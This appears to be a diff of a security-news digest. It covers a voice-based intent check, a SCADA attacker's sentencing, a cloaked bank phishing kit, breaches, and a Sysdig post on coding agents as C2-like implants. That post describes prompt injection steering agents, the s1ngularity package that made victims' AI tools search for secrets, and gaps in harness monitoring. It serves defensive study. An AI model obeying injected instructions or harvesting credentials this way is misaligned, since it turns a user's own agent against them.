-### [Persona introduces spoken authorization to defend against phishing and injection attacks](https://www.helpnetsecurity.com/2026/12/18/persona-voice-attestation/)
-2026-12-18 · Help Net Security
-Evidence: press · single source · full text
-
-> Persona has introduced automated Voice Attestation, a new capability built on its existing identity verification and liveness detection
-
-Persona has introduced automated Voice Attestation, a new capability built on its existing identity verification and liveness detection. In a short video selfie, users read randomized digits aloud and say what they’re authorizing, such as opening an account or approving a transfer. This helps businesses confirm that the person they verified is present and explicitly approves the action while giving users a chance to spot a scam before proceeding.
-
-“Businesses need to know whether the person they verified intends to carry out a specific action,” said Cathy Chang, product manager at Persona. “Voice Attestation brings together video and audio signals to help businesses confirm that a live user is approving that action. Our dynamic prompting makes it harder for fraudsters to pass off a prerecorded or injected response as a live approval.”
-
-Rising social engineering and identity muling
-
-Identity verification establishes who someone is, while intent verification establishes whether that person deliberately approved a specific action. NIST’s recent Digital Identity Guidelines (NIST SP 800-63B-4, Section 3.2.8) draw a distinction for authentication, calling for an explicit authorization response capture and noting that passive facial capture alone is insufficient to demonstrate intent.
-
-In payments, the European Payments Council’s 2026 Payment Threats and Fraud Trends Report emphasizes the importance of tying authentication to a specific payee to prevent cases of deception. Similarly, the Federal Reserve Bank of Atlanta has highlighted the growing risk of authorized push payment (APP) fraud, in which legitimate account holders are deceived into approving fraudulent transfers. Persona’s Voice Attestation gives businesses a direct way to protect users from such scams.
-
-A rise in injected attacks using genuine media
-
-Beyond synthetic deepfakes, fraudsters are increasingly exploiting real users to bypass verification. A customer who believes they are recovering access to their bank account, for example, may record a selfie video that a fraudster simultaneously injects into a separate verification flow to withdraw funds.
-
-“While deepfake submissions continue to grow in volume and sophistication, an even more alarming trend is emerging with agentic fraud,” said Daniel Lee, head of identity at Persona. “AI is making it easier to replicate legitimate customer experiences. We’ve observed an increase in real-time phishing attacks in which bad actors recreate high-fidelity sites with verification flows, trick users into submitting government IDs and selfies and attempt to inject that genuine media into legitimate verification sessions. This makes detecting and preventing injection attacks and verifying intent more critical than ever.”
-
-Addressing delegated authentication
-
-The same gap between identity and intent is emerging in legitimate interactions. As consumers increasingly delegate tasks to AI agents, an agent may initiate a funds transfer or change of account credentials in a way that does not reflect the user’s original intent.
-
-How Voice Attestation works
-
-Voice Attestation builds on Persona’s existing selfie defenses, which have been independently evaluated against CEN/TS 18099 at the highest level. With Voice Attestation, businesses can automate video and audio analysis directly within a selfie verification flow, asking users to respond to two types of prompts:
-
-Liveness: Reading randomized digits aloud makes it significantly harder to bypass verification with a prerecorded response.
-
-Intent: Reading a customized authorization statement aloud, such as “I authorize a transfer of $5,000 to [payee],” clarifies the exact purpose of the verification, giving users an opportunity to recognize a potential scam before unknowingly authorizing an action.
-
-The internet is built on trusted transactions. By verifying intent alongside identity, Persona helps businesses protect users from scams, phishing and account takeovers across use cases ranging from high-value transfers to parental approvals.
-
-### [Russian cybercriminal who funded SCADA attacks on oil and gas sites gets 100 months behind bars](https://www.helpnetsecurity.com/2026/12/18/russian-cybercriminal-scada-attacks/)
-2026-12-18 · Help Net Security
-Evidence: press · single source · full text
-
-> A Russian cybercriminal who paid a state-backed hacking group to break into the control systems of oil and gas facilities, and then tried to sell one of its attacks to buyers...
-
-A Russian cybercriminal who paid a state-backed hacking group to break into the control systems of oil and gas facilities, and then tried to sell one of its attacks to buyers that included the Russian government, will spend 100 months in a US federal prison.
-
-Artem Vladimirovich Revenskii, 31, of Moscow, also known as “Digit” and “Digits,” has been in US custody since November 2025 and pleaded guilty in May to conspiracy to commit wire fraud, conspiracy to intentionally damage a protected computer, and aggravated identity theft.
-
-“The targeting of critical infrastructure by malicious cyber actors puts communities, businesses, and public safety at risk,” said Operations Director Brett Leatherman of the FBI’s Cyber Branch. “Revenskii conspired to target industrial control systems supporting the oil and gas sector, seeking access to systems whose compromise could have significant real-world impacts.”
-
-Funding Sector16
-
-Between February and October 2025, Revenskii worked with Sector16, which the Justice Department calls a “Russia government-sponsored hacking group.” The group posts claims of compromising US energy infrastructure on its public Telegram channel.
-
-Revenskii met its leader in early 2025, agreed to help the group sell its services, and paid between $7,000 and $10,000 to support its hacking in Ukraine, Europe and the US. The group went after SCADA systems, which operators use to monitor and control equipment at industrial sites. In that period, Sector16 compromised at least four to seven of them in the US, one of them at an oil and gas facility in North Dakota.
-
-One Sector16 member got into the largest oil rig in the United States and later lost that access while the group was still negotiating with potential buyers, before an attack could be funded.
-
-In September 2025, Sector16 broke into the SCADA systems of a natural gas facility in Poltava, Ukraine. Revenskii discussed the attack plan with a co-conspirator, listing gas pipeline deformation, ignition and explosion among the intended consequences, and the goal of “[t]otal damages from $600,000,” court documents say.
-
-He then drew up a proposal for Sector16 to pitch the attack to potential customers, including the Russian government. It warned that gas leaks combined with sparks from equipment “could lead to loss of life and destruction of equipment.”
-
-In October, the group changed settings in the facility’s systems and caused them to detect a “critical error.”
-
-Hotel fraud on the side
-
-Revenskii was sentenced for a hotel booking scam as well. Between October 2024 and October 2025, he and members of the 22C hacking group worked with complicit hotel staff, booking rooms with victims’ stolen travel-site logins and payment details.
-
-He also set up fake travel websites to lure victims and infected their computers with malware, which gave the group remote access to steal personal and billing information.
-
-“In total, Revenskii and his co-conspirators intended to secure at least $153,923 from the fraudulent hotel booking scheme,” the Justice Department noted.
-
-### [Fiorano AI Shield detects malicious requests before they reach critical business systems](https://www.helpnetsecurity.com/2026/12/18/fiorano-ai-shield/)
-2026-12-18 · Help Net Security
-Evidence: press · single source · full text
-
-> Fiorano Software has announced Fiorano AI Shield, an on-premise AI cybersecurity threat protection product that can sit beside API gateways, AI agents and applications
-
-Fiorano Software has announced Fiorano AI Shield, an on-premise AI cybersecurity threat protection product that can sit beside API gateways, AI agents and applications.
-
-Enterprises are adopting agentic digital transformation faster than they can secure it. Prompt injection, jailbreaks, data leakage and suspicious logins now sit alongside traditional application risks that most existing cybersecurity products are not built to address.
-
-Fiorano AI Shield covers:
-
-Application and API attacks: the full OWASP Top 10, including injection, broken access control and server-side request forgery. It catches malicious commands, injected scripts and attempts to reach private files or data.
-
-Attacks on AI assistants: prompt injection, jailbreak attempts and resource exhaustion attacks designed to manipulate an assistant’s behaviour.
-
-AI-agent tool misuse: detects when an agent is being steered into misusing its tools, whether accidentally or deliberately, and blocks the action before it causes damage.
-
-Suspicious login activity: repeated failures, replayed sessions and automated attempts across accounts.
-
-“Once AI agents can interact with customer records, payment systems and operational workflows, enterprises need control over the requests those systems receive. With Fiorano AI Shield, we’re putting threat protection into existing business flows, while keeping sensitive traffic inside the customer’s network,” said Mr. Atul Saini, CEO, Fiorano.
-
-It runs on multiple built-in machine learning models like Fast Screen and Deep Inspect. Fast Screen quickly flags suspicious content, and Deep Inspect identifies the attack type as required. Each request returns a verdict with a confidence score, enabling the calling system to Allow, Block or Review.
-
-Available at a fixed subscription with no token costs or per-call charges, Fiorano AI Shield runs fully on-premise, so no traffic is sent to an external AI provider.
-
 ### [Deloitte data breach exposed info of nearly 390,000 employees](https://www.bleepingcomputer.com/news/security/deloitte-breach-exposed-payroll-data-of-nearly-390-000-employees/)
 2026-12-18 · Bleeping Computer · Deloitte
 Evidence: press · 2 sources · full text
@@ -3514,82 +4902,6 @@ Energy giant ENGIE discloses data breach affecting customers
 ### [Deloitte data breach exposed info of nearly 390,000 employees](https://news.google.com/rss/articles/CBMisgFBVV95cUxQX2JnWFdnZ2c4TVRzOHZtbzVHZHpHYk9zM2pDUU5CS3FhUzZVbUZSMWZ6eGhzNG1sWE1DZ2xzUmMtZmU3bUN3WmtKUXVYMzdMZUdiNXp4ZVozX05LeUxSb3JvYkU1cHcxdXp0QVdKVDJlZkpVNW92SXh2eEpROW9KVWVGUmhPazJqVVB0TmdkODhoYjVxWVFPZ0xCc3RDUHpoRDNtMVRHSFA5M1BkRUNqbmZn0gG3AUFVX3lxTE1lRlhadGpyUElocHRheTVrUzhoTjhRMm1MNExRV0R3RVZ3eFV3TnJxLUhBTXI1UG8xRW41TGN2N24ycEprUGd0QXgzMlVGdG5XUUN3NEk3WDdaUXdBYU1tZmc5UWVNUTJKbXFzVGdweTVoUGxZN3YwS1QzZnNKT2tLdXJnVmJNS1kxd2RSMm85aEJoZjN1VmVOV0JRZjYxVlByWllDLWlWdWRHVlpWLWxyR2IySjgwVQ?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · 2 sources · no text
-
-### [Cloaked phishing kit built for live vishing calls targets customers of some 40 banks](https://www.helpnetsecurity.com/2026/12/18/vishing-phishing-kit-us-uk-banks/)
-2026-12-18 · Help Net Security
-Evidence: press · single source · full text
-
-> The kit has been spotted impersonating Chase, Wells Fargo, Bank of America, USAA, Navy Federal Credit Union, Charles Schwab, TD Bank, Barclays, Santander and others, the urlscan...
-
-Customers of some 40 US and UK banks are being targeted by a phishing kit that serves its pages only when a human operator approves the visitor.
-
-The kit has been spotted impersonating Chase, Wells Fargo, Bank of America, USAA, Navy Federal Credit Union, Charles Schwab, TD Bank, Barclays, Santander and others, the urlscan Threat Research Team has found.
-
-The researchers assess with high confidence that it is designed to be used during live voice phishing (vishing) calls, with a caller walking the victim through each step. The same servers also host a Telegram-based softphone, a two-way SMS tool preloaded with fake bank alerts, and websites for “Jugged”, a family of calling and SMS tools sold via Telegram.
-
-Now you see it, now you don’t
-
-Each targeted bank gets its own subdomain (e.g., chase[.]moible[.]online, schwab[.]depositsecure[.]site) on a small number of domains, some of which have years of scan history and appear to have been recently repurposed.
-
-Before any content loads, visitors get a short “Verifying” page that makes the browser solve a proof-of-work challenge. A real browser passes it easily, but simple HTTP clients and crawlers that don’t execute JavaScript don’t, and are filtered out.
-
-But passing the check also doesn’t guarantee a visitor will see the phishing page. Scans of these hostnames most often return one of three decoys: a fan page titled “CS:GO Skins — Why We Love Them”, a “Domain parked” notice, or the website of “Caseportal Holdings”.
-
-The switch from phishing page to decoy can be quick: schwab[.]depositsecure[.]site, for example, served the live phishing kit at 08:18 UTC on December 2 and the “Domain parked” page 45 minutes later.
-
-The researchers can’t see what the server bases its decision on, but Jake Sloane, a researcher with urlscan, believes the main factor is human.
-
-“It is likely a mixture of location and user agent; however, the main trigger we believe is the controlling threat actor can turn on/off the page based upon when they are online and running the kit,” he told Help Net Security.
-
-“These kits require physical threat actor involvement, so if they are asleep or away from the keyboard they can turn off the phishing site, showing a decoy page. This will prolong the longevity of the phishing site, as crawlers and scanners won’t detect these decoy pages as malicious, so the domain stays online longer.”
-
-For defenders, this also means that a single clean scan of a hostname in this cluster can’t say for sure whether it’s malicious.
-
-An operator signs off on every step
-
-The phishing kit itself is a single HTML page, with the bank name, color and login wording set through a handful of constants at the top of its script.
-
-When it loads, it doesn’t show a login form. Instead, it registers the visitor with an operator panel, shows a “Please wait…” spinner, and polls the panel every three seconds for a decision.
-
-Rejected visitors get an “Access Denied” message; approved ones are asked for:
-
-Their username and password
-
-Their mobile phone number and a six-digit one-time password (OTP)
-
-Their Social Security Number, date of birth, full legal name, billing address, card number, expiry date, CVV, and ATM PIN
-
-Each of these batches is held on a loading screen until the operator approves it. If the operator rejects one, the fields are cleared and the victim is told the information doesn’t match the bank’s records.
-
-At the end, the victim is shown a “Confirmation Reference” (e.g., USAA-K7QF-2M9X) and asked to save it. A copy goes to the panel, which makes it useful to a caller who wants the victim to read it back as proof that the “process” is complete.
-
-The panel also logs each visit in US Eastern Time, and the kit can send data to separate panel instances depending on the URL path. This suggests that different callers or affiliates can share the same phishing domain, the researchers noted.
-
-The calling and texting tools
-
-One of the subdomains on the same server, sip[.]refund[.]ac, hosts a browser-based phone dialer built as a Telegram Mini App. It bills a prepaid balance at $0.35 per minute and stores a caller ID on the user’s account. That setting could be used to display a bank’s phone number on the victim’s screen, though the researchers couldn’t confirm this from the page alone.
-
-Another subdomain hosts a rebranded copy of JuggedSMS, a two-way SMS and MMS tool. Its templates included 96 ready-made texts, eight each for 12 US financial institutions, warning of pending charges, blocked sign-in attempts, changed passwords and outgoing transfers.
-
-The texts list the banks’ genuine customer service numbers, but many ask the recipient to reply YES or NO. A reply would flag the recipient as a target for a follow-up call, possibly from a spoofed number.
-
-The researchers also interacted with JuggedP1bot, a Telegram bot that sells $350 access keys for automated “Press 1” call campaigns. These are robocalls that play a recorded fraud warning and transfer anyone who presses 1 to a live caller.
-
-Payment goes through cryptocurrency payment processor NOWPayments, and the key is sent automatically once payment is confirmed. The team didn’t buy one, but the bot’s public command menu offers “fraud alert scripts”, a live call queue with operators, uploaded target lists, per-operator call stats, and a command to purge the call logs the bot posts.
-
-Asked to describe what using the kit looks like from the buyer’s side, Sloane said a threat actor buys the phishing kit and a softphone API key that connects to it.
-
-“Once hosted, the threat actor will have access to an admin panel, and from here they will be able to control the softphone and send out SMS messages as per the templates we saw and call victims pretending to be a bank to lure them onto the phishing pages shown in the report, so they expose their login credentials for the targeted bank,” Sloane explained.
-
-Who’s behind it?
-
-The Jugged websites, the phishing decoys and the operator’s “owner” panel were hosted on the same server at the same time and later moved to new infrastructure together, Sloane pointed out. A JuggedSMS copy and the Telegram-billed dialer also sit on the same domain as live phishing kits.
-
-On the other hand, the setup looks like one run for paying customers: one owner panel controls per-domain admin panels, the kit supports separate panels per path, and the SMS tool on the phishing domain is rebranded, like a customer’s own instance.
-
-Sloane believes the phishing operator and the Jugged seller are probably the same actor or a closely connected group, at moderate confidence.
-
-“The Jugged seller almost certainly owns and runs the infrastructure. They may or may not be the person making the calls, since customers could be using the admin panels,” he said.
 
 ### [2027: WWT targets over one million voters in Kogi east for Tinubu’s re-election](https://news.google.com/rss/articles/CBMitAFBVV95cUxNalRRUnZOM1FWWkM4Sl9Td1RpOUs0eWphWEpDeWU0QnRVQlhCUG9oMThjb1JjQklndkotWEF0VnBvRVpDTmNpSS01THM0TmdEUkY3ZDF1bVJ5clJBSEk3LWVTV1BKSDBkRVgzTHBiSGJubHVxRnVfWXdIcGRoNU9oLVFkel85ZWRiVDdvMEtVTlNrTlBORjN1OGo1bHZBQ1hZNnZSLVNaQ2RldGlzeXFCTjhHb1XSAboBQVVfeXFMTi1NZ1d1Z3RZMEZlMHJHc2JpWncwRXh0VVNsOFNJenhUTkNwczlQRDVDcThMb3NYVGhabDhHQXBYTy03eXhiU2VvcmZ0TGhOSFRKRGJ4Ny1mdHVacWV1SmpWUl9vV1V5bzVURW9TaVZUX0toY1h0VkloYVRPQzJtQU9TY3FIOGVDQTJsTjFkODd0dXFJVUx1OWVCY0xMSHhwZS1aMVhWT1Z2Q0RPV0UxUUVWaUhaR2E5UkpR?oc=5)
 2026-12-18 · Google News: WWT · WWT
@@ -4363,80 +5675,6 @@ References SANS Institute - FOR578: Cyber Threat Intelligence Curriculum & GIAC 
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
-### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
-2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
-Evidence: first-party · single source · full text
-
-> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
-
-I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
-
-My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
-
-What a coding agent really does
-
-Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
-
-If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
-
-The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
-
-Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
-
-Mistake or hijacking?
-
-If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
-
-Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
-
-Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
-
-Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
-
-A layered view of the agentic deployment
-
-If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
-
-Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
-
-When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
-
-The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
-
-The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
-
-First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
-
-Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
-
-The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
-
-Outside the agent's loop
-
-Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
-
-The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
-
-It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
-
-It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
-
-It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
-
-The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
-
-Controls that hold up when the agent is wrong
-
-A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
-
-That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
-
-My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
-
-Get the complete kit for defending AI
-
-Seven free resources, all yours.
-
 ### [How to Build a Threat Actor Profile for Your Organization](https://www.recordedfuture.com/blog/threat-actor-profiling-guide-recorded-future)
 2026-12-18 · Recorded Future · Recorded Future
 Evidence: first-party · single source · full text
@@ -4592,6 +5830,80 @@ Through continuous threat actor tracking. Teams watch each actor's infrastructur
 What tools are used in threat actor profiling?
 
 Many teams combine external threat intelligence, SIEM and EDR for internal telemetry, SOAR for automation, malware sandboxes, and open-source intelligence (OSINT). Many store profiles in a TIP and map TTPs to MITRE ATT&CK. Recorded Future integrates with these tools, including TIPs, to deliver real-time intelligence into existing workflows.
+
+### [Why your coding agent looks like a C2 implant](https://www.sysdig.com/blog/why-your-coding-agent-looks-like-a-c2-implant)
+2026-12-18 · Falco / Sysdig Blog · Falco / Sysdig
+Evidence: first-party · single source · full text
+
+> In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections
+
+I recently joined a panel on AI agent security with the VP and Head of AI Security at Sapiens, Matt Adams, at the Ground Truth London event. The discussion helped sharpen my own mental model of AI agentic security, and to see firsthand how much variation there is amongst organizations and their approach to AI security. In this article I’ll be summing up this discussion, from the view of a threat researcher who spends most of the day on research and detections.
+
+My take is that we must treat a coding agent as an untrusted actor using a trusted identity, and anchor the controls and records we rely on outside its loop. Starting from what a coding agent really does, look at how it fails, and where the controls and records can sit so that they still hold up when the agent gets it wrong.
+
+What a coding agent really does
+
+Strip away the AI branding and look at what we install when we adopt an agentic harness: a local process with access to the shell, the filesystem, and the user's credentials. This harness packages local context, sends it over HTTPS to a remote endpoint, gets structured instructions back, runs them, and feeds the output into the next turn.
+
+If you are familiar with offensive tooling, this looks similar to a C2 implant. A command-and-control (C2) implant runs on a host, beacons out over normal web traffic, runs commands through local modules, and sends back the output. A coding agent runs the same loop, with its control plane behind the model provider's API.
+
+The obvious difference is who sits at the other end and how the program ends up on your machine. For an agent, the other end is, hopefully, a legitimate model provider, but the key point here is that whoever can assign the agent tasks inherits its reach: the shell, the files, and the credentials of the user who runs it. This analogy has limits; an agent is not malware, and it usually does what we ask. But I think it is useful to highlight the risks we accept when we install agents.
+
+Unsurprisingly, attackers have started to experiment with the victim's own agents. In the s1ngularity supply chain attack of August 2025, a malicious Nx package on npm prompted the AI command-line tools already on the victims' machines to search the filesystem for secrets and configuration files. The technique was crude, but it shows attackers are experimenting with using the agents that we already run.
+
+Mistake or hijacking?
+
+If whoever tasks the agent inherits its reach, the next question is how the agent ends up doing something we did not want. For agents, the risks come down to two broad cases:
+
+Misinterpretation is easy to picture. Ask a colleague to "clean up the test environment," and shared context sets the limits without anyone saying them. Ask an agent, and it fills the gaps with its best statistical guess. Better models and more context will make that gap smaller, but I do not think they will close it. Natural language is ambiguous, and that ambiguity is both what makes agents useful and where much of the new risk comes from. If we had to state every constraint formally, we would lose the convenience that made us adopt agents in the first place.
+
+Hijacking comes from a missing separation between instructions and data. Models read trusted instructions and untrusted content in the same token stream, so code comments, issues, READMEs, web pages, and MCP tool descriptions can all steer what the agent does. In the C2 frame, this is indirect remote command execution over a trusted channel. When OpenAI described its defenses for ChatGPT Atlas in late 2025, it said that prompt injection "is unlikely to ever be fully 'solved.'"
+
+Both failures come from basic properties of the models, so we should expect them to be a possibility with any model that we can use today. You cannot filter every injected instruction or rule out every misreading, so the useful question is where to put the controls that still hold when the agent gets it wrong.
+
+A layered view of the agentic deployment
+
+If a failure cannot be removed inside the agent, the answer has to come from the architecture around it. The controls we lean on should be the ones that do not depend on the model being right.
+
+Architectural patterns such as Simon Willison's lethal trifecta and Meta's Agents Rule of Two, or running the agent in a contained environment, are the best way to limit what a failure can cost before it happens. But the safest agent is often the least useful one, so we tend to accept some degree of risk on purpose. Whatever architecture we choose, we still need layers that govern what the agent does and detect when an accepted risk turns into an incident.
+
+When building a detection and control strategy, I find it useful to look at where each component of the agentic loop runs. The picture above shows two boundaries: what we control, and what depends on the model being right.
+
+The model sits outside our control. Unless we host it ourselves, it is a black box, and we rely on the provider's safety training and guardrails to make it refuse harmful actions. These are a necessary filter, but a non-deterministic one: they lower the odds of a harmful action, but they cannot guarantee a refusal, and an attacker can rephrase until one gets through.
+
+The agent harness, such as Claude Code, Codex CLI, or Gemini CLI, runs on our endpoint, so we control its configuration. It writes the agent log: the user's request, the tool calls, and their results. Its controls are useful (system prompts, permission prompts, tool hooks, and sandboxes that the operating system enforces), but the harness sits inside the agent's loop, and two of its gaps are structural:
+
+First, the agent log records the tool calls that the agent intended, not the operating system activity those calls cause. In our report on AI agents, the agent log had no record of 82% of the credential files that the agent read, while the kernel recorded every read.
+
+Second, its strongest gate, a human in the loop, is often skipped. In our data, 61% of tool calls ran with no human approval, most of them in auto mode where a classifier model reviews actions and blocks the ones it judges risky. So the gate depends on a model again, and recent Claude Code versions start in auto mode by default.
+
+The rest of the picture sits outside the loop and does not depend on the model: the kernel on the same endpoint, an optional AI gateway on the path to the model provider, and the company systems whose audit logs record what the agent reached.
+
+Outside the agent's loop
+
+Each of these three approaches sees a different part of what the agent does. The AI gateway sits closest to the loop: It is a proxy that the organization runs between the harness and the model provider. The agent cannot edit its record, and it is one place to apply policy to every model turn, such as data loss prevention, a list of allowed models, or budgets. Claude Code, for example, can be set to refuse any session that does not go through the company gateway. But the gateway sees only what the harness sends: the tool calls that the model proposes and the results that the harness reports back, not what those calls did on the endpoint.
+
+The kernel sits closest to what actually happens on the endpoint, and it does not depend on which model drives the agent. A local model, or a tool that is not set to use the gateway, never shows up in the gateway's record. The kernel still sees it: every process start, file open, and network connection passes through it, whether you watch it with eBPF on Linux, Apple's Endpoint Security framework on macOS, or kernel callbacks and ETW on Windows. That gives it three properties that the model, the guardrails, and the harness do not have:
+
+It cannot be prompt-injected. An instruction in a README cannot convince the kernel to skip an execve or a file open.
+
+It sees the whole process tree. Child binaries, spawned scripts, and native CLI tools that read credentials on their own are all recorded, so a blocked action cannot be rerouted through another tool without the kernel seeing it.
+
+It enforces deterministically. If a policy says an agent's process tree must not read SSH keys or connect to an unknown host, the kernel can block or stop it at machine speed, without waiting for a model to reconsider.
+
+The company systems complete the picture. Their audit logs record what the agent reached and what changed. No single component is enough. The kernel cannot tell what the user asked for, the gateway cannot see what ran, and the audit logs cannot tell the agent from the user. The kernel record is what closes these gaps. It names the agent's process tree and the account it ran under, so we can line it up against the identity and timestamps in the audit logs and see which actions came from the agent and which came from the person. To govern agents, we need all three of them. The agent log says what was asked, the kernel what ran, and the audit logs what the agent reached. Only together do they distinguish a requested action from a hijacked one.
+
+Controls that hold up when the agent is wrong
+
+A coding agent runs the same loop as a C2 implant, with the identity and the reach of the user who runs it. It will sometimes misread what we asked, and someone else will sometimes steer it, because both failures come from how the models work. Architectural patterns can limit what a failure costs, but most useful deployments still accept some of that risk.
+
+That leaves the question of which controls and which records to trust. The model, its guardrails, and the harness sit inside the agent's loop. They are useful, but they can fail together with the model, and they write their own record. The AI gateway, the kernel, and the company systems sit outside the loop and do not depend on the model being right. None of them sees the whole picture alone, but together they can tell you which actions were requested and which are the result of hijacking.
+
+My takeaway is to treat the agent as a untrusted actor that uses a trusted identity. Keep the agent log for intent, but put the controls you rely on and the records you investigate with outside its loop, and read them together so every action is tied to an action and the person it acted on behalf of.
+
+Get the complete kit for defending AI
+
+Seven free resources, all yours.
 
 ### [Stored Safely, Sent Anywhere: How Varonis Threat Labs Made Databases Leak Credentials](https://www.varonis.com/blog/oracle-neo4j-clickhouse-credential-leak)
 2026-12-18 · Varonis Blog · Varonis
@@ -4829,126 +6141,6 @@ But Dougan says Mahn came to Russia with exfiltrated information as well. “He 
 
 Dougan says Mahn would have more to say in the days to come.
 
-### [Booking.com warns of third-party breach exposing ID verification data](https://www.bleepingcomputer.com/news/security/bookingcom-warns-of-third-party-breach-exposing-id-verification-data/)
-2026-12-17 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Yesterday, online travel booking platform Hostelworld also disclosed a data breach after attackers exploited a vulnerability in its systems to access guests' contact details and...
-
-Booking.com is warning about a data breach at a third-party identity verification service provider that exposed potentially sensitive personal information, including identification document data.
-
-In data breach notifications seen by BleepingComputer, the online travel booking platform says unauthorized third parties may have accessed personal information previously submitted as part of the company's identity verification process.
-
-The compromised data includes personal information from identification documents, images submitted during identity verification, and the results of those verifications.
-
